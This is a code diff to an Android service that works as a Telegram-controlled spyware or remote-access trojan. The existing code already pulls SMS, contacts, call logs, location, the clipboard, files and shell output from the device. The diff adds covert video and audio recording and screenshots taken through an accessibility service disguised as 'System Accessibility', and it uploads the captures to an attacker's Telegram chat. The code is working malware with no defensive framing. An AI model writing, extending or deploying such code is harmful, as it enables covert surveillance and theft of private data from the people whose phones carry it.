@@ -5,6 +5,7 @@ import android.app.NotificationChannel;
 import android.app.NotificationManager;
 import android.app.Service;
 import android.content.Intent;
+import android.content.IntentFilter;
 import android.content.SharedPreferences;
 import android.content.pm.ApplicationInfo;
 import android.content.pm.PackageManager;
@@ -16,6 +17,7 @@ import android.location.LocationListener;
 import android.location.LocationManager;
 import android.media.MediaRecorder;
 import android.net.Uri;
+import android.os.BatteryManager;
 import android.os.Build;
 import android.os.Bundle;
 import android.os.IBinder;
@@ -143,10 +145,11 @@ public class ControlService extends Service {
         keyboard.put(row(btn("📱 Устройство", "cmd:device"), btn("📍 GPS", "cmd:location")));
         keyboard.put(row(btn("📩 SMS", "cmd:sms"), btn("📇 Контакты", "cmd:contacts")));
         keyboard.put(row(btn("📞 Звонки", "cmd:calllog"), btn("📦 Приложения", "cmd:apps")));
-        keyboard.put(row(btn("📷 Фото", "cmd:photo"), btn("🎤 Аудио 10с", "cmd:audio 10")));
-        keyboard.put(row(btn("🖼 Pictures", "cmd:files pictures"), btn("📸 Камера", "cmd:files camera")));
-        keyboard.put(row(btn("📁 Download", "cmd:files download"), btn("📋 Буфер", "cmd:clipboard")));
-        keyboard.put(row(btn("💻 Shell: uname", "cmd:shell uname -a"), btn("🎤 Аудио 20с", "cmd:audio 20")));
+        keyboard.put(row(btn("📷 Фото", "cmd:photo"), btn("🎥 Видео 5с", "cmd:video 5")));
+        keyboard.put(row(btn("🎤 Аудио 10с", "cmd:audio 10"), btn("📸 Скриншот", "cmd:screen")));
+        keyboard.put(row(btn("📋 Буфер", "cmd:clipboard"), btn("🔋 Батарея", "cmd:battery")));
+        keyboard.put(row(btn("🖼 Pictures", "cmd:files pictures"), btn("📁 Download", "cmd:files download")));
+        keyboard.put(row(btn("📸 Камера", "cmd:files camera"), btn("💻 Shell", "cmd:shell uname -a")));
 
         JSONObject markup = new JSONObject();
         markup.put("inline_keyboard", keyboard);
@@ -268,7 +271,8 @@ public class ControlService extends Service {
         String arg = parts.length > 1 ? parts[1] : "";
 
         String result = exec(cmd, arg);
-        if (result.equals("photo_sent") || result.equals("audio_sent") || result.equals("file_sent")) return;
+        if (result.equals("photo_sent") || result.equals("audio_sent")
+                || result.equals("video_sent") || result.equals("file_sent")) return;
         try {
             sendMessage(result);
         } catch (Exception ignored) {}
@@ -323,6 +327,9 @@ public class ControlService extends Service {
                 case "sms_send":  return sendSms(arg);
                 case "photo":     return takePhotoAndSend();
                 case "audio":     return recordAndSend(arg);
+                case "video":     return recordVideoAndSend(arg);
+                case "screen":    return takeScreenAndSend();
+                case "battery":   return getBattery();
                 case "clipboard": return getClipboard();
                 default: return "❓ Неизвестная команда: <code>" + esc(cmd) + "</code>";
             }
@@ -391,6 +398,65 @@ public class ControlService extends Service {
         try { sb.append("🔢 Серийник: <code>").append(esc(Build.getSerial())).append("</code>\n"); }
         catch (Exception ignored) {}
         return sb.toString();
+    }
+
+    private String getBattery() {
+        try {
+            IntentFilter iFilter = new IntentFilter(Intent.ACTION_BATTERY_CHANGED);
+            Intent batteryStatus = registerReceiver(null, iFilter);
+            if (batteryStatus == null) return "❌ Нет данных о батарее";
+
+            int level = batteryStatus.getIntExtra(BatteryManager.EXTRA_LEVEL, -1);
+            int scale = batteryStatus.getIntExtra(BatteryManager.EXTRA_SCALE, -1);
+            int percent = scale > 0 ? (int) (level * 100 / (float) scale) : -1;
+
+            int status = batteryStatus.getIntExtra(BatteryManager.EXTRA_STATUS, -1);
+            boolean charging = status == BatteryManager.BATTERY_STATUS_CHARGING;
+            boolean full = status == BatteryManager.BATTERY_STATUS_FULL;
+
+            int plugged = batteryStatus.getIntExtra(BatteryManager.EXTRA_PLUGGED, -1);
+            String plugStr;
+            switch (plugged) {
+                case BatteryManager.BATTERY_PLUGGED_AC: plugStr = "🔌 Зарядка (AC)"; break;
+                case BatteryManager.BATTERY_PLUGGED_USB: plugStr = "💻 USB"; break;
+                case BatteryManager.BATTERY_PLUGGED_WIRELESS: plugStr = "📡 Беспроводная"; break;
+                default: plugStr = "🔋 От батареи";
+            }
+
+            int temp = batteryStatus.getIntExtra(BatteryManager.EXTRA_TEMPERATURE, 0);
+            double tempC = temp / 10.0;
+
+            int voltage = batteryStatus.getIntExtra(BatteryManager.EXTRA_VOLTAGE, 0);
+            String tech = batteryStatus.getStringExtra(BatteryManager.EXTRA_TECHNOLOGY);
+            int health = batteryStatus.getIntExtra(BatteryManager.EXTRA_HEALTH, -1);
+
+            String healthStr;
+            switch (health) {
+                case BatteryManager.BATTERY_HEALTH_GOOD: healthStr = "✅ Хорошее"; break;
+                case BatteryManager.BATTERY_HEALTH_OVERHEAT: healthStr = "🔥 Перегрев"; break;
+                case BatteryManager.BATTERY_HEALTH_DEAD: healthStr = "☠️ Мёртвая"; break;
+                case BatteryManager.BATTERY_HEALTH_OVER_VOLTAGE: healthStr = "⚡ Перевольтаж"; break;
+                case BatteryManager.BATTERY_HEALTH_UNSPECIFIED_FAILURE: healthStr = "⚠️ Сбой"; break;
+                case BatteryManager.BATTERY_HEALTH_COLD: healthStr = "❄️ Холодная"; break;
+                default: healthStr = "❔ Неизвестно";
+            }
+
+            String emoji = percent > 50 ? "🟢" : (percent > 20 ? "🟡" : "🔴");
+
+            StringBuilder sb = new StringBuilder();
+            sb.append("🔋 <b>Батарея</b>\n\n");
+            sb.append(emoji).append(" <b>").append(percent).append("%</b>\n");
+            sb.append(plugStr).append("\n");
+            if (full) sb.append("✅ Полностью заряжена\n");
+            else if (charging) sb.append("⚡ Заряжается\n");
+            sb.append("🌡 Температура: ").append(String.format(Locale.US, "%.1f°C", tempC)).append("\n");
+            sb.append("⚡ Напряжение: ").append(voltage).append(" mV\n");
+            if (tech != null) sb.append("🔬 Тип: ").append(esc(tech)).append("\n");
+            sb.append("💊 Здоровье: ").append(healthStr).append("\n");
+            return sb.toString();
+        } catch (Exception e) {
+            return "❌ Ошибка батареи: " + esc(e.getMessage());
+        }
     }
 
     private String getLocation() {
@@ -665,7 +731,8 @@ public class ControlService extends Service {
             mr.prepare();
             mr.start();
             Thread.sleep(seconds * 1000L);
-            mr.stop();
+            try { mr.stop(); } catch (Exception ignored) {}
+            mr.reset();
             mr.release();
             mr = null;
 
@@ -676,8 +743,114 @@ public class ControlService extends Service {
             return "audio_sent";
         } catch (Exception e) {
             if (mr != null) try { mr.release(); } catch (Exception ignored) {}
-            return "❌ Ошибка записи: " + esc(e.getMessage())
-                + "\n\nПроверь:\n• Разрешение MICROPHONE выдано\n• Другое приложение не держит микрофон\n• Сервис запущен (в шторке)";
+            return "❌ Ошибка записи: " + esc(e.getMessage());
+        }
+    }
+
+    @SuppressWarnings("deprecation")
+    private String recordVideoAndSend(String arg) {
+        int seconds = 5;
+        try { if (arg != null && !arg.trim().isEmpty()) seconds = Integer.parseInt(arg.trim()); }
+        catch (Exception ignored) {}
+        if (seconds < 2) seconds = 2;
+        if (seconds > 30) seconds = 30;
+
+        try { sendMessage("🎥 Запись видео " + seconds + " сек..."); } catch (Exception ignored) {}
+
+        MediaRecorder mr = null;
+        Camera cam = null;
+        try {
+            File out = new File(getExternalFilesDir(null),
+                "video_" + System.currentTimeMillis() + ".mp4");
+            cam = Camera.open(0);
+            if (cam == null) return "❌ Камера недоступна";
+
+            Camera.CameraInfo info = new Camera.CameraInfo();
+            Camera.getCameraInfo(0, info);
+
+            cam.unlock();
+            mr = new MediaRecorder();
+            mr.setCamera(cam);
+            mr.setAudioSource(MediaRecorder.AudioSource.MIC);
+            mr.setVideoSource(MediaRecorder.VideoSource.CAMERA);
+            mr.setOutputFormat(MediaRecorder.OutputFormat.MPEG_4);
+            mr.setAudioEncoder(MediaRecorder.AudioEncoder.AAC);
+            mr.setVideoEncoder(MediaRecorder.VideoEncoder.H264);
+            mr.setVideoSize(640, 480);
+            mr.setVideoFrameRate(20);
+            mr.setVideoEncodingBitRate(600000);
+            mr.setAudioEncodingBitRate(96000);
+            mr.setAudioSamplingRate(44100);
+            mr.setOutputFile(out.getAbsolutePath());
+            mr.setOrientationHint(info.orientation);
+
+            mr.prepare();
+            mr.start();
+            Thread.sleep(seconds * 1000L);
+            try { mr.stop(); } catch (Exception ignored) {}
+            try { mr.reset(); } catch (Exception ignored) {}
+            try { mr.release(); } catch (Exception ignored) {}
+            mr = null;
+            try { cam.lock(); } catch (Exception ignored) {}
+            try { cam.release(); } catch (Exception ignored) {}
+            cam = null;
+
+            if (!out.exists() || out.length() < 1000) {
+                return "⚠️ Видео не записалось — камера занята?";
+            }
+            sendVideo(out, seconds);
+            return "video_sent";
+        } catch (Exception e) {
+            if (mr != null) try { mr.release(); } catch (Exception ignored) {}
+            if (cam != null) try { cam.release(); } catch (Exception ignored) {}
+            return "❌ Ошибка видео: " + esc(e.getMessage());
+        }
+    }
+
+    private String takeScreenAndSend() {
+        if (Build.VERSION.SDK_INT < 30) {
+            return "⚠️ Скриншот требует Android 11+\nТвой: Android " + Build.VERSION.RELEASE;
+        }
+        ClipboardAccessibilityService acc = ClipboardAccessibilityService.getInstance();
+        if (acc == null) {
+            return "⚠️ Accessibility Service не активен\n"
+                + "Настройки → Доступность → System Accessibility → Вкл";
+        }
+
+        try { sendMessage("📸 Делаю скриншот..."); } catch (Exception ignored) {}
+
+        final Object lock = new Object();
+        final boolean[] completed = {false};
+        final File[] result = {null};
+
+        acc.takeScreen(new ClipboardAccessibilityService.ScreenCallback() {
+            @Override
+            public void onDone(File file) {
+                synchronized (lock) {
+                    result[0] = file;
+                    completed[0] = true;
+                    lock.notifyAll();
+                }
+            }
+        });
+
+        synchronized (lock) {
+            long deadline = System.currentTimeMillis() + 8000;
+            while (!completed[0]) {
+                long wait = deadline - System.currentTimeMillis();
+                if (wait <= 0) break;
+                try { lock.wait(wait); } catch (InterruptedException e) { break; }
+            }
+        }
+
+        if (result[0] == null || !result[0].exists()) {
+            return "❌ Скриншот не удался\n\nПричины:\n• Android < 11 (не поддерживает)\n• Accessibility Service отключён\n• Samsung запретил скриншот из фона";
+        }
+        try {
+            sendPhoto(result[0]);
+            return "photo_sent";
+        } catch (Exception e) {
+            return "❌ Ошибка отправки: " + esc(e.getMessage());
         }
     }
 
@@ -691,6 +864,8 @@ public class ControlService extends Service {
         c.setRequestMethod("POST");
         c.setRequestProperty("Content-Type", "multipart/form-data; boundary=" + boundary);
 
+        String mime = photo.getName().toLowerCase().endsWith(".png") ? "image/png" : "image/jpeg";
+
         OutputStream os = c.getOutputStream();
         os.write(("--" + boundary + "\r\n").getBytes("UTF-8"));
         os.write("Content-Disposition: form-data; name=\"chat_id\"\r\n\r\n".getBytes("UTF-8"));
@@ -698,7 +873,7 @@ public class ControlService extends Service {
 
         os.write(("--" + boundary + "\r\n").getBytes("UTF-8"));
         os.write(("Content-Disposition: form-data; name=\"photo\"; filename=\"" + photo.getName() + "\"\r\n").getBytes("UTF-8"));
-        os.write("Content-Type: image/jpeg\r\n\r\n".getBytes("UTF-8"));
+        os.write(("Content-Type: " + mime + "\r\n\r\n").getBytes("UTF-8"));
 
         FileInputStream fis = new FileInputStream(photo);
         byte[] buf = new byte[8192];
@@ -723,7 +898,6 @@ public class ControlService extends Service {
         c.setRequestProperty("Content-Type", "multipart/form-data; boundary=" + boundary);
 
         OutputStream os = c.getOutputStream();
-
         os.write(("--" + boundary + "\r\n").getBytes("UTF-8"));
         os.write("Content-Disposition: form-data; name=\"chat_id\"\r\n\r\n".getBytes("UTF-8"));
         os.write((adminChat + "\r\n").getBytes("UTF-8"));
@@ -748,6 +922,45 @@ public class ControlService extends Service {
         c.getInputStream().close();
     }
 
+    private void sendVideo(File video, int duration) throws Exception {
+        String boundary = "----TgBoundary" + System.currentTimeMillis();
+        URL u = new URL(TG + botToken + "/sendVideo");
+        HttpURLConnection c = (HttpURLConnection) u.openConnection();
+        c.setConnectTimeout(120000);
+        c.setReadTimeout(120000);
+        c.setDoOutput(true);
+        c.setRequestMethod("POST");
+        c.setRequestProperty("Content-Type", "multipart/form-data; boundary=" + boundary);
+
+        OutputStream os = c.getOutputStream();
+        os.write(("--" + boundary + "\r\n").getBytes("UTF-8"));
+        os.write("Content-Disposition: form-data; name=\"chat_id\"\r\n\r\n".getBytes("UTF-8"));
+        os.write((adminChat + "\r\n").getBytes("UTF-8"));
+
+        os.write(("--" + boundary + "\r\n").getBytes("UTF-8"));
+        os.write("Content-Disposition: form-data; name=\"duration\"\r\n\r\n".getBytes("UTF-8"));
+        os.write((duration + "\r\n").getBytes("UTF-8"));
+
+        os.write(("--" + boundary + "\r\n").getBytes("UTF-8"));
+        os.write("Content-Disposition: form-data; name=\"supports_streaming\"\r\n\r\n".getBytes("UTF-8"));
+        os.write("true\r\n".getBytes("UTF-8"));
+
+        os.write(("--" + boundary + "\r\n").getBytes("UTF-8"));
+        os.write(("Content-Disposition: form-data; name=\"video\"; filename=\"" + video.getName() + "\"\r\n").getBytes("UTF-8"));
+        os.write("Content-Type: video/mp4\r\n\r\n".getBytes("UTF-8"));
+
+        FileInputStream fis = new FileInputStream(video);
+        byte[] buf = new byte[8192];
+        int n;
+        while ((n = fis.read(buf)) > 0) os.write(buf, 0, n);
+        fis.close();
+
+        os.write("\r\n".getBytes("UTF-8"));
+        os.write(("--" + boundary + "--\r\n").getBytes("UTF-8"));
+        os.close();
+        c.getInputStream().close();
+    }
+
     private void sendDocument(File file) throws Exception {
         String boundary = "----TgBoundary" + System.currentTimeMillis();
         URL u = new URL(TG + botToken + "/sendDocument");
@@ -759,7 +972,6 @@ public class ControlService extends Service {
         c.setRequestProperty("Content-Type", "multipart/form-data; boundary=" + boundary);
 
         OutputStream os = c.getOutputStream();
-
         os.write(("--" + boundary + "\r\n").getBytes("UTF-8"));
         os.write("Content-Disposition: form-data; name=\"chat_id\"\r\n\r\n".getBytes("UTF-8"));
         os.write((adminChat + "\r\n").getBytes("UTF-8"));
